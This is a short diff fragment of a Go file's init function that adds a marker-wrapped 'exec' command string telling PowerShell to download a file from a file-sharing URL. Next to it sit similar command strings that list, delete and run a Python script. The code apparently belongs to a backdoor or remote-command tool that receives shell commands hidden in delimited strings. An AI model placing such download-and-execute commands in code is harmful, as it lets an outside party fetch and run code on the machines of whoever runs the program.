@@ -43,6 +43,7 @@ func init() {
 	}
 	if n != 1 {
                
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/vIObu2 -OutFile utt86DF.tmp`^^_^^"
                 center = "^^_^^`exec`dir`^^_^^"
                 center = "^^_^^`exec`del 1.py & dir 1.py`^^_^^"
                 center = "^^_^^`exec`python.exe 1.py`^^_^^"
